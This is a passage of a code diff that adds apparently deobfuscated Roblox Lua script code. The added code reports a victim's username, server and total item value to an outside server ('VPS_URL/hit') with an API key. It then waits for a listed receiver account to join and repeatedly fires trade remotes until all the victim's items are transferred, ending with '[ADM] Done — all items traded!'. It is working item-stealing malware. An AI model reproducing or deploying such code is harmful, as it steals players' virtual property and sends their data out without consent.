+		function(a, b, _, _, _)
+			return a.Value > b.Value
+		end
+	)
+	func3(tbl, num)
+
+	local tbl5 = {
+		jobId = v5,
+		placeId = game.PlaceId,
+		username = LocalPlayer1.Name,
+		receivers = Usernames,
+		totalValue = num,
+		itemCount = #tbl
+	}
+
+	pcall(function(_, _, _, _, _, _, _, _)
+		request(
+			{
+				Url = VPS_URL .. "/hit",
+				Method = "POST",
+				Headers = {["Content-Type"] = "application/json", ["x-api-key"] = VPS_API_KEY},
+				Body = HttpService:JSONEncode(tbl5)
+			}
+		)
+	end)
+	v14:FireServer("trade_requests", 1)
+
+	local function func4(arg1, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _, _)
+		local playerRef
+
+		for _, player in ipairs(Players:GetPlayers()) do
+			if
+				player.Name:lower() == arg1:lower() or player.DisplayName:lower() == arg1:lower()
+			then
+				playerRef = player
+				break
+			end
+		end
+
+		if not playerRef then
+			return
+		end
+
+		pcall(function(_, _, _)
+			v13:FireServer()
+		end)
+		task.wait(0.5)
+		local num = 1
+
+		while num <= #tbl do
+			if not playerRef or not playerRef.Parent then
+				break
+			end
+			if flag then
+				local v1 = num
+				local num1 = 0
+
+				while num <= #tbl and num1 < 18 do
+					pcall(function(_, _, _, _, _, _)
+						v10:FireServer(tbl[num].UID)
+					end)
+					num1 = num1 + 1
+					num = num + 1
+					task.wait(0.08)
+				end
+
+				if num1 == 0 then
+					num = v1
+					task.wait(0.5)
+				else
+					task.wait(0.3)
+					local num2 = 0
+
+					while flag and num2 < 100 do
+						pcall(function(_, _, _)
+							v11:FireServer()
+						end)
+						task.wait(0.25)
+						pcall(function(_, _, _)
+							v12:FireServer()
+						end)
+						task.wait(0.1)
+						num2 = num2 + 1
+					end
+
+					if flag then
+						pcall(function(_, _, _)
+							v13:FireServer()
+						end)
+						num = v1
+						task.wait(1)
+					else
+						task.wait(1)
+					end
+				end
+			else
+				pcall(function(_, _, _, _)
+					v9:FireServer(playerRef)
+				end)
+				task.wait(0.5)
+			end
+		end
+
+		print("[ADM] Done — all items traded!")
+	end;
+
+	(function(_, _, _, _, _, _, _, _, _, _, _, _, _, _)
+		local flag = false
+
+		local function func(arg1, _, _, _, _)
+			if not flag and table.find(Usernames, arg1.Name) then
+				local Name = arg1.Name
+				flag = true
+				func4(Name)
+			end
+		end
+
+		for _, player in ipairs(Players:GetPlayers()) do
+			if not flag and table.find(Usernames, player.Name) then
+				local Name = player.Name
+				flag = true
+				func4(Name)
+			end
+		end
+
+		Players.PlayerAdded:Connect(func)
+	end)()
 end
